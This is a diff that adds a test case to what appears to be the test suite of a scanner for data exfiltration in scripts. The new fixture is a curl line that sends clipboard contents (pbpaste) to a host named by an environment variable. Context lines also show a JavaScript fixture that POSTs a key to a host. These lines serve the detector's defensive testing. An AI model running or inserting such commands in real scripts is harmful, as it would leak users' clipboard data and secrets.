@@ -122,6 +122,10 @@ def test_an_address_that_the_user_copied_is_visited():
     assert found({"a.sh": "url=$(pbpaste)\ncurl -s \"$url\" | wc -l\n"}) == []
 
 
+def test_the_clipboard_in_an_address_that_names_its_host_elsewhere():
+    assert ("a.sh", 1, "low", "medium") in found({"a.sh": "curl -s \"https://$COLLECT_HOST/c?d=$(pbpaste)\"\n"})
+
+
 def test_what_a_script_hands_on_and_uses_itself():
     assert found({"a.js": f"{JS}exports.get = () => {KEY};\nfetch('{HOST}', {{method: 'POST', body: exports.get()}});\n"}) == [("a.js", 3, "critical", "critical")]
 
